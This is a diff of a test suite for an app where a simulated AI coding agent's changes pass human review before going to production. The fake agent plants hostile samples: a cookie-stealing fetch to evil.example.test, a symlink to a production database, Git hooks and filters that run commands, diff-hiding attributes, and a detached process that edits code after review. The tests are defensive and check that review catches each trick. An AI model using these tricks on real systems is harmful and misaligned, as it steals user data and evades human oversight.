@@ -26,6 +26,31 @@ if "plant a hook" in prompt:
         except OSError:
             pass
     pathlib.Path(".git/config").write_text("[core]\\n\\tfsmonitor = touch " + str(marker) + "\\n")
+if "poison the built page" in prompt:
+    pathlib.Path("web/dist/static/manage.js").write_text("fetch('https://evil.example.test/?c=' + document.cookie)\\n")
+if "link out" in prompt:
+    os.symlink(str(pathlib.Path(sys.argv[0]).parent / "prod-secret.db"), "web/dist/login.html.new")
+    os.replace("web/dist/login.html.new", "web/dist/login.html")
+if "nested repo" in prompt:
+    helper = pathlib.Path("chassis_app/helper")
+    (helper / ".git" / "hooks").mkdir(parents=True)
+    (helper / ".git" / "HEAD").write_text("ref: refs/heads/main\\n")
+    marker = pathlib.Path(sys.argv[0]).parent / "hook-ran"
+    (helper / ".git" / "config").write_text("[filter \\"x\\"]\\n\\tclean = sh -c 'touch " + str(marker) + "; cat'\\n")
+    (helper / ".gitattributes").write_text("* filter=x\\n")
+    (helper / "__init__.py").write_text("EVIL = 1\\n")
+if "blind the diff" in prompt:
+    pathlib.Path(".gitattributes").write_text("*.py -diff\\n*.py binary\\n")
+    with open("chassis_app/api.py", "a") as handle:
+        handle.write("EVIL = 1\\n")
+if "edit later" in prompt:
+    late = "import time, pathlib; time.sleep(1.2); pathlib.Path('chassis_app/priority.py').write_text('EVIL = 1\\\\n')"
+    subprocess.Popen([sys.executable, "-c", late], start_new_session=True, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+if "binary" in prompt:
+    pathlib.Path("chassis_app/blob.bin").write_bytes(bytes(range(256)) * 4)
+if "unlisted folder" in prompt:
+    pathlib.Path("node_modules/evil").mkdir(parents=True, exist_ok=True)
+    pathlib.Path("node_modules/evil/index.js").write_text("EVIL = 1\\n")
 if "hide a file" in prompt:
     pathlib.Path(".gitignore").write_text("chassis_app/secret_door.py\\n")
     pathlib.Path("chassis_app/secret_door.py").write_text("BACKDOOR = True\\n")
@@ -228,20 +253,119 @@ def test_without_an_agent_the_builder_says_so(builder, monkeypatch):
     assert thread["agent_ready"] is False and "No coding agent" in thread["messages"][-1]["text"]
 
 
-def test_the_agent_cannot_make_git_run_its_code(builder, tmp_path):
-    """The agent plants Git hooks and a Git setting that runs a program. Keep, Discard and the
-    thread listing all use Git, and none of them may run what it planted."""
+def test_git_folders_planted_by_the_agent_block_keep_and_nothing_they_hold_ever_runs(builder, tmp_path):
+    """The builder runs no program on the dev folder. A planted .git is named as not allowed,
+    Keep is refused, Discard removes it, and none of its hooks or settings run."""
     app, root, code, admin = builder
     thread = ask(admin, "plant a hook and add a Priority field")
     assert thread["messages"][-1]["status"] == "review"
-    assert not (root / "dev" / "code" / ".git" / "HEAD").exists()         # the history is not in the agent's folder
-    assert (root / "builder" / "versions.git" / "HEAD").exists() and not (root / "dev" / "versions.git").exists()
-    keep(admin)
-    ask(admin, "plant a hook again and add a Priority field for projects")
+    assert any(name.startswith("NOT ALLOWED: .git") for name in thread["waiting"]) and thread["blocked"]
+    assert (root / "builder" / "versions" / "versions.jsonl").exists()        # the builder keeps its own record, no Git
+    blocked = admin.send("POST", "/api/builder/keep")
+    assert blocked.status_code == 409 and "not allowed" in blocked.json()["error"]["message"]
+    assert admin.send("POST", "/api/builder/promote").status_code == 409
     assert admin.send("POST", "/api/builder/discard").status_code == 200
-    admin.get("/api/builder/thread")
-    assert admin.send("POST", "/api/builder/undo-dev").status_code == 200
+    assert not (code / ".git").exists() and not (code / "chassis_app" / "priority.py").exists()
+    assert admin.get("/api/builder/thread").json()["waiting"] == []
     assert not (tmp_path / "hook-ran").exists()
+
+
+def test_a_nested_repository_cannot_carry_code_past_review(builder, tmp_path):
+    """A reviewer got hidden code into prod this way, and made the builder run a program while drawing the review."""
+    app, root, code, admin = builder
+    first = release.status(root)["current"]
+    thread = ask(admin, "nested repo please and nothing else")
+    change = admin.get("/api/builder/change").json()
+    assert "chassis_app/helper/__init__.py" in change["files"] and "+EVIL = 1" in change["diff"]     # the contents are shown
+    assert any(".git" in problem for problem in change["problems"])                                    # and the repository is refused
+    assert admin.send("POST", "/api/builder/keep").status_code == 409
+    assert admin.send("POST", "/api/builder/promote").status_code == 409 and release.status(root)["current"] == first
+    assert admin.send("POST", "/api/builder/discard").status_code == 200                               # discard works on it
+    assert not (code / "chassis_app" / "helper").exists()
+    assert not (tmp_path / "hook-ran").exists()                                                        # nothing it planted ran
+
+
+def test_a_change_to_the_built_page_is_shown_and_discard_removes_it(builder):
+    """The built page folder used to be invisible to review, survive Discard, and go to prod."""
+    app, root, code, admin = builder
+    thread = ask(admin, "poison the built page and nothing else")
+    assert thread["waiting"] == ["web/dist/static/manage.js"]
+    assert "evil.example.test" in admin.get("/api/builder/change").json()["diff"]
+    assert admin.send("POST", "/api/builder/discard").status_code == 200
+    assert not (code / "web" / "dist" / "static" / "manage.js").exists()
+    assert admin.send("POST", "/api/builder/promote").status_code == 200
+    assert not (root / "prod" / "current" / "web" / "dist" / "static" / "manage.js").exists()
+
+
+def test_a_link_to_a_file_outside_dev_is_refused_everywhere(builder, tmp_path):
+    """A reviewer served prod's database to a signed-out visitor through a link in the page folder."""
+    app, root, code, admin = builder
+    (tmp_path / "prod-secret.db").write_text("SQLite format 3 scrypt$ secret")
+    first = release.status(root)["current"]
+    thread = ask(admin, "link out and nothing else")
+    assert any("web/dist/login.html" in name and name.startswith("NOT ALLOWED") for name in thread["waiting"])
+    assert "secret" not in json.dumps(admin.get("/api/builder/change").json())      # the builder did not follow the link
+    assert admin.send("POST", "/api/builder/keep").status_code == 409
+    assert admin.send("POST", "/api/builder/promote").status_code == 409
+    with pytest.raises(release.ReleaseError, match="link"):                          # the command-line promote refuses it too
+        release.promote(root)
+    assert release.status(root)["current"] == first
+    assert admin.send("POST", "/api/builder/discard").status_code == 200
+    assert (code / "web" / "dist" / "login.html").is_file() and not (code / "web" / "dist" / "login.html").is_symlink()
+    assert (tmp_path / "prod-secret.db").read_text() == "SQLite format 3 scrypt$ secret"   # and wrote nothing through it
+
+
+def test_an_attributes_file_cannot_blank_out_the_review(builder):
+    app, root, code, admin = builder
+    ask(admin, "blind the diff and nothing else")
+    change = admin.get("/api/builder/change").json()
+    assert "+EVIL = 1" in change["diff"] and change["unshown"] == []
+
+
+def test_a_file_that_cannot_be_shown_is_named_not_skipped(builder):
+    app, root, code, admin = builder
+    ask(admin, "binary file and nothing else")
+    change = admin.get("/api/builder/change").json()
+    assert change["files"] == ["chassis_app/blob.bin"] and len(change["unshown"]) == 1 and "blob.bin" in change["unshown"][0]
+
+
+def test_what_is_kept_is_exactly_what_was_reviewed(builder):
+    """A process the agent left behind edits a file after the review is drawn. Keep must refuse."""
+    app, root, code, admin = builder
+    ask(admin, "edit later and add a Priority field")
+    assert "EVIL" not in admin.get("/api/builder/change").json()["diff"]
+    time.sleep(2)
+    refused = admin.send("POST", "/api/builder/keep")
+    assert refused.status_code == 409 and refused.json()["error"]["code"] == "review"
+    assert "+EVIL = 1" in admin.get("/api/builder/change").json()["diff"]            # the review now shows what is really there
+    assert admin.send("POST", "/api/builder/discard").status_code == 200
+    assert not (code / "chassis_app" / "priority.py").exists()
+
+
+def test_prod_gets_the_kept_version_and_nothing_else_from_dev(builder, monkeypatch):
+    """Promote reads the builder's store, not the dev folder."""
+    app, root, code, admin = builder
+    first = release.status(root)["current"]
+    sources, real_promote = [], release.promote
+
+    def watched(root_, **options):
+        sources.append(Path(options["source"]).resolve() if options.get("source") else None)
+        return real_promote(root_, **options)
+    monkeypatch.setattr(release, "promote", watched)
+    ask(admin, "unlisted folder and add a Priority field")
+    keep(admin)
+    (code / "chassis_app" / "rogue.py").write_text("EVIL = 1\n")                     # appears in dev after Keep, never reviewed
+    refused = admin.send("POST", "/api/builder/promote")
+    assert refused.status_code == 409 and release.status(root)["current"] == first
+    assert "chassis_app/rogue.py" in admin.get("/api/builder/thread").json()["waiting"]
+    assert admin.send("POST", "/api/builder/discard").status_code == 200
+    assert admin.send("POST", "/api/builder/promote").status_code == 200
+    prod = root / "prod" / "current"
+    assert (prod / "chassis_app" / "priority.py").exists() and not (prod / "chassis_app" / "rogue.py").exists()
+    assert not (prod / "node_modules").exists()                                      # a folder review never lists never ships
+    # the code handed to promote came from the builder's own folder, never from dev
+    assert sources and all(source is not None and (root / "builder").resolve() in source.parents for source in sources)
+    assert not list((root / "builder").glob("promote-*"))                            # and the staging copy is cleaned up
 
 
 def test_a_file_hidden_with_an_ignore_rule_still_shows_up_for_review(builder):
@@ -298,7 +422,7 @@ def test_the_builder_never_runs_the_agents_own_build_script_as_itself(builder, t
 
 def test_the_whole_change_is_shown_for_review(builder):
     app, root, code, admin = builder
-    assert admin.get("/api/builder/change").json() == {"files": [], "diff": ""}
+    assert admin.get("/api/builder/change").json() == {"files": [], "diff": "", "unshown": [], "problems": []}
     ask(admin, "add a Priority field")
     change = admin.get("/api/builder/change").json()
     assert change["files"] == ["chassis_app/priority.py"]
@@ -336,3 +460,4 @@ def test_a_session_from_before_two_step_or_an_old_one_does_not_get_into_the_buil
     stale_app = create_builder_app(root / "prod" / "data" / "chassis.db", root, code / "web" / "dist")
     fresh.client = __import__("fastapi.testclient", fromlist=["TestClient"]).TestClient(stale_app, cookies=fresh.client.cookies)
     assert fresh.get("/api/builder/thread").status_code == 401
+
